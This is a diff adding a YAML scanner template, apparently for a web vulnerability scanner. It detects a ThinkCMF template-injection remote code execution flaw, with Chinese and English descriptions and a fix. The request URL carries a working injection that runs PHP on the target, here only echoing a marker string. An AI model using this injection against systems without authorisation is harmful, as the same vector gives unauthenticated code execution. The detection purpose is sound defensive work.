@@ -1,0 +1,69 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-exp-thinkcmf-fetch-template-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/index.php?a=fetch&templateFile=public/index&prefix=1&content=%3Cphp%3Eecho%20%22ts7f3a9c2e8b1d4p6%22%3B%3C%2Fphp%3E'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: fetch 动作将 content 参数作为模板内容渲染，<php> 标签内代码被执行并回显固定标记
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: ThinkCMF
+Lang: [php]
+Tags: [rce, template-injection]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkCMF X fetch/display 模板注入远程代码执行（标记回显探测）
+    Description: |
+      ThinkCMF X1.6.0 ~ X2.2.3 基于 ThinkPHP 3.2.3，Index 控制器的 fetch/display 动作允许
+      通过 GET 参数 templateFile / content 直接控制模板渲染内容且无鉴权。模板引擎会解析
+      content 中的 <php> 标签并执行其中 PHP 代码，导致前台任意代码执行。
+      判定依据（标记回显）：探测 payload 仅执行 echo "ts7f3a9c2e8b1d4p6"，只有模板注入
+      真实生效、代码被引擎解析执行，响应体才会包含标记 ts7f3a9c2e8b1d4p6；不写文件、
+      不执行系统命令，完全无害且误报率低。
+      已知边界：仅覆盖 ThinkCMF X1.6 ~ 2.2.x（修复版本已禁用该写法）；若目标框架对
+      <php> 标签做了替换过滤则不命中。
+    Solution: |
+      升级 ThinkCMF 至 2.2.3 以上并按官方公告修改 Application/Common/... 模板引擎配置；
+      禁止 fetch/display 动作接受外部传入的模板内容，后台开启时也应对 content 参数过滤
+      <php> 标签。
+  en:
+    Name: ThinkCMF X fetch Template Injection RCE (Marker Echo Probe)
+    Description: |
+      ThinkCMF X1.6.0 - X2.2.3 is built on ThinkPHP 3.2.3; the Index controller's
+      fetch/display actions accept templateFile / content GET parameters that directly
+      control rendered template content without authentication. The template engine
+      evaluates <php> tags inside content, leading to unauthenticated code execution.
+      Detection (marker echo): the probe only executes echo "ts7f3a9c2e8b1d4p6"; the
+      marker appears in the response only when template injection actually evaluates —
+      no file write, no system command, harmless and low false positives.
+      Known limits: covers ThinkCMF X1.6 - 2.2.x only (fixed versions disable this);
+      targets whose engine strips <php> tags will not match.
+    Solution: |
+      Upgrade ThinkCMF beyond 2.2.3 per the vendor advisory; never let fetch/display accept
+      externally controlled template content and filter <php> tags from the content parameter.
